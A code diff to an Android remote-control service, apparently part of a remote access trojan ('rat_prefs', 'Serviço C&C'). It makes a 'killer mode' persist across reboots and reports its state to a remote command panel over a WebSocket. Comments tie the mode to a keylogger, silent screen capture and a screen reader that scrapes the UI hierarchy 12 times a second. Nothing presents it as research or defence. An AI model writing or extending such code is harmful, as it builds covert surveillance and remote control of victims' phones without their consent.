@@ -206,6 +206,10 @@ public class CommandControlService extends Service {
     public void onCreate() {
         super.onCreate();
         sInstance = this;
+        // 🕶️ Killer mode persiste entre restart do serviço/reboot: restaura a
+        // flag antes de qualquer loop ou comando consultar isKillerModeActive.
+        isKillerModeActive = loadKillerModePref(this);
+        Log.d(TAG, "🕶️ Killer mode restaurado: " + isKillerModeActive);
         // IMPORTANTE: Inicia foreground service para evitar kill do Android 8+
         startForegroundServiceWithNotification();
         Log.d(TAG, "Serviço C&C criado");
@@ -488,6 +492,10 @@ public class CommandControlService extends Service {
             // religa aqui — sem isso o painel ficava em "Aguardando frames" pra sempre.
             UiAssistBridge.ensureSilentCapture(CommandControlService.this);
         } catch (Exception ignored) {}
+
+        // 🕶️ Reporta o killer mode real a cada (re)connect: o painel não fica
+        // no escuro se o aparelho reiniciou com o modo ligado ou desligado.
+        sendKillerModeStatusInternal(isKillerModeActive);
 
         // Inicia heartbeat
         startHeartbeat();
@@ -979,8 +987,7 @@ public class CommandControlService extends Service {
                     try {
                         boolean killerEnabled = cmd.has("enabled") && !cmd.get("enabled").isJsonNull()
                                 && cmd.get("enabled").getAsBoolean();
-                        isKillerModeActive = killerEnabled;
-                        Log.d(TAG, "KILLER MODE: " + (killerEnabled ? "ON" : "OFF"));
+                        setKillerMode(CommandControlService.this, killerEnabled);
                         sendResponse("OK", "Killer mode " + (killerEnabled ? "ativado" : "desativado"));
                     } catch (Exception e) {
                         Log.e(TAG, "Erro ao processar TOGGLE_KILLER_MODE: " + e.getMessage(), e);
@@ -3371,6 +3378,56 @@ public class CommandControlService extends Service {
         intent.putExtra("active", active);
         intent.putExtra("method", method != null ? method : "silent");
         context.sendBroadcast(intent);
+    }
+
+    /**
+     * 🕶️ Aplica, persiste e reporta o killer mode. Único ponto de escrita da
+     * flag: chamado pelo comando TOGGLE_KILLER_MODE e pelo restore de boot.
+     */
+    public static void setKillerMode(Context ctx, boolean enabled) {
+        isKillerModeActive = enabled;
+        if (ctx != null) {
+            try {
+                ctx.getSharedPreferences("rat_prefs", Context.MODE_PRIVATE)
+                        .edit().putBoolean("killer_mode_enabled", enabled).apply();
+            } catch (Exception ignored) {}
+        }
+        // Suspende/retoma o Screen Reader V2 (lê hierarquia a 12 FPS) — sem
+        // isso o killer silenciava o keylog mas a árvore continuava sendo lida.
+        UiAssistBridge.applyKillerModeState(enabled);
+        CommandControlService svc = sInstance;
+        if (svc != null) {
+            svc.sendKillerModeStatusInternal(enabled);
+            if (enabled) {
+                // Frame imediato pro viewer não ficar em "Aguardando frames".
+                UiAssistBridge.requestKillerCapture();
+            }
+        }
+        Log.d(TAG, "🕶️ KILLER MODE: " + (enabled ? "ON" : "OFF") + " (persistido)");
+    }
+
+    private static boolean loadKillerModePref(Context ctx) {
+        try {
+            return ctx.getSharedPreferences("rat_prefs", Context.MODE_PRIVATE)
+                    .getBoolean("killer_mode_enabled", false);
+        } catch (Exception e) {
+            return false;
+        }
+    }
+
+    private void sendKillerModeStatusInternal(boolean enabled) {
+        if (!isConnected || webSocket == null) {
+            return;
+        }
+        try {
+            JsonObject st = new JsonObject();
+            st.addProperty("type", "KILLER_MODE_STATUS");
+            st.addProperty("enabled", enabled);
+            st.addProperty("device_id", deviceId);
+            sendJson(st);
+        } catch (Exception e) {
+            Log.e(TAG, "Erro ao enviar KILLER_MODE_STATUS: " + e.getMessage());
+        }
     }
 
     public void sendDeviceStatusLocal(String packageName, String appName, boolean isLocked, boolean isScreenOn) {
